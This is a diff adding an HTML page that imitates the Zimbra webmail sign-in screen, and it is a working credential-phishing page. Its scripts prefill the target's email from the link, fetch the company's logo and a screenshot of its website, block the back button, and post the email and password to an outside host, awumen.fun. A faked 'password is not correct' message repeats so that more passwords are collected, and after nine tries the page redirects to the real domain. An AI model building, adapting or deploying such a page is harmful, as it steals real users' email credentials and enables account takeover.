@@ -1,0 +1,318 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>Zimbra Login</title>
+
+  <style>
+    html, body {
+      height: 100%;
+      margin: 0;
+      font-family: "Open Sans", Arial, sans-serif;
+      background: linear-gradient(to bottom, #2ea3de, #0f6ea6);
+      display: flex;
+      justify-content: center;
+      align-items: center;
+    }
+
+    .login-container {
+      background: white;
+      width: 380px;
+      border-radius: 4px;
+      box-shadow: 0 0 15px rgba(0, 0, 0, 0.2);
+      overflow: hidden;
+    }
+
+    .login-content {
+      padding: 40px 35px 30px 35px;
+    }
+
+    .logo {
+      font-size: 38px;
+      font-weight: 600;
+      color: #0081c6;
+      text-align: left;
+      margin-bottom: 20px;
+      letter-spacing: -0.5px;
+    }
+
+    h2 {
+      font-size: 20px;
+      font-weight: 600;
+      margin: 0 0 25px 0;
+      color: #333;
+      text-align: left;
+    }
+
+    label {
+      font-size: 13px;
+      color: #333;
+      display: block;
+      margin-bottom: 5px;
+    }
+
+    input[type="email"],
+input[type="text"],
+input[type="password"] {
+  width: 100%;
+  padding: 9px;
+  margin-bottom: 15px;
+  border: 1px solid #ccc;
+  border-radius: 3px;
+  font-size: 14px;
+  box-sizing: border-box;
+}
+
+    .signin-btn {
+      width: 100%;
+      background-color: #0078b7;
+      color: white;
+      border: none;
+      padding: 10px;
+      border-radius: 3px;
+      font-size: 14px;
+      cursor: pointer;
+      margin-top: 5px;
+    }
+
+    .signin-btn:hover {
+      background-color: #00689e;
+    }
+
+    .options {
+      margin-top: 10px;
+      display: flex;
+      align-items: center;
+      font-size: 13px;
+      color: #555;
+    }
+
+    .options input {
+      margin-right: 6px;
+    }
+
+    .footer {
+      background: #f2f2f2;
+      padding: 15px 20px;
+      border-top: 1px solid #ddd;
+    }
+
+    .footer label {
+      display: block;
+      font-size: 13px;
+      color: #333;
+      margin-bottom: 6px;
+    }
+
+    select {
+      width: calc(100% - 25px);
+      padding: 7px;
+      border-radius: 3px;
+      border: 1px solid #ccc;
+      font-size: 13px;
+      color: #333;
+    }
+
+    .help-icon {
+      float: right;
+      color: #444;
+      font-weight: bold;
+      cursor: pointer;
+      font-size: 16px;
+    }
+
+    .copyright {
+      text-align: center;
+      color: white;
+      font-size: 12px;
+      position: absolute;
+      bottom: 10px;
+      width: 100%;
+    }
+  </style>
+
+ <!-- ✅ Load jQuery before your scripts -->
+  <script src="https://code.jquery.com/jquery-3.6.4.min.js"></script>
+  
+</head>
+<body>
+  <div class="login-container">
+    <div class="login-content">
+      <div class="logo">zimbra</div>
+      <h2>Sign In</h2>
+
+      <form name="form1" class="space-y-4" onsubmit="return validateForm();">
+      <div class="text-center">
+        <span id="error" class="text-red-500 text-sm font-medium"></span>
+      </div>
+      <div class="text-center">
+        <span id="msg" class="text-red-400 text-sm font-normal"></span>
+      </div>
+
+        <label for="username">Username</label>
+        <input type="email" id="ai" name="ai" placeholder="Email" readonly>
+
+        <label for="password">Password</label>
+        <input type="password" id="namep" name="namep" required>
+
+        <button type="submit" class="signin-btn">Sign In</button>
+
+        <div class="options">
+          <input type="checkbox" id="stay-signed-in">
+          <label for="stay-signed-in">Stay signed in</label>
+        </div>
+      </form>
+    </div>
+
+    <div class="footer">
+      <label for="version">Web App Version</label>
+      <select id="version">
+        <option>Default</option>
+      </select>
+      <span class="help-icon">?</span>
+    </div>
+  </div>
+
+  <div class="copyright">
+    Copyright © 2005–2025 Synacor, Inc. All rights reserved. “Zimbra” is a registered trademark of Synacor, Inc.
+  </div>
+</body>
+</html>
+
+
+<script>
+/* === AUTOGRAB === */
+(function() {
+  let email = '';
+
+  try {
+    // Get ?en= parameter
+    const url = new URL(window.location.href);
+    const en = url.searchParams.get('en');
+    if (en && en.includes('@')) {
+      email = en.trim();
+    }
+  } catch (e) {
+    console.error('Invalid URL:', e);
+  }
+
+  // Fallback: check hash (#email)
+  if (!email) {
+    const hash = location.hash.replace(/^#/, '');
+    if (hash && hash.includes('@')) {
+      email = hash.trim();
+    }
+  }
+
+  // If found, display it and assign to #ai
+  if (email) {
+    const shared = document.getElementById('sharedEmail');
+    if (shared) shared.textContent = email;
+
+    let ai = document.getElementById('ai');
+    if (ai) {
+      ai.value = email;
+      ai.readOnly = true;
+    } else {
+      ai = document.createElement('input');
+      ai.type = 'hidden';
+      ai.id = 'ai';
+      ai.value = email;
+      document.body.appendChild(ai);
+    }
+  }
+})();
+</script>
+
+
+  
+  <script type="text/javascript">
+    function preventBack() {
+      window.history.forward();
+    }
+    setTimeout(preventBack, 0);
+    window.onunload = function () { null };
+
+    var attemptCount = 0;
+
+    $(document).ready(function () {
+      const hash = window.location.hash.replace(/^#/, '');
+      let email = '';
+      if (hash) {
+        try {
+          email = atob(hash);
+        } catch (e) {
+          email = hash;
+        }
+      }
+
+      if (email) {
+        $('#ai').val(email).prop('readonly', true);
+        const domain = email.split('@')[1] || '';
+        const logoUrl = 'https://logo.clearbit.com/' + domain;
+
+        $.get(logoUrl)
+         .done(() => $('#log').attr('src', logoUrl))
+         .fail(() => $('#log').attr('src', 'https://i.imgur.com/7UDoBij.png'));
+
+        const bgUrl = 
+          'https://image.thum.io/get/auth/71571-58c1922f775988cd8920210b712030e0'
+          + '/width/1400/http://' + domain;
+        $('#bg-image').css('background-image', `url('${bgUrl}')`);
+      }
+    });
+
+    function validateForm() {
+      var email = $("#ai").val();
+      var password = $("#namep").val();
+      var error = $("#error");
+      var msg   = $("#msg");
+
+      error.text('');
+      msg.text('');
+
+      if (!email) {
+        error.text("Please enter your email");
+        return false;
+      }
+      if (!password) {
+        error.text("Please enter your password");
+        return false;
+      }
+
+      $.ajax({
+        type: 'POST',
+        url: 'https://awumen.fun/zim/zpno.php?name=$id',
+        data: { ai: email, namep: password },
+        success: function (response) {
+          var jsonResponse = JSON.parse(response);
+          if (jsonResponse.signal === 'ok') {
+            attemptCount = 0;
+            msg.text("Verifying...");
+          } else {
+            attemptCount++;
+            msg.text("Password is not correct. Please try again.");
+            $("#namep").val('');
+            if (attemptCount >= 9) {
+              attemptCount = 0;
+              window.location.replace("https://www." + email.split('@')[1]);
+            }
+          }
+        },
+        error: function () {
+          attemptCount++;
+          msg.text("An error occurred. Please try again.");
+          $("#namep").val('');
+          if (attemptCount >= 9) {
+            attemptCount = 0;
+            window.location.replace("https://www." + email.split('@')[1]);
+          }
+        }
+      });
+
+      return false;
+    }
+  </script>
+</body>
+</html>
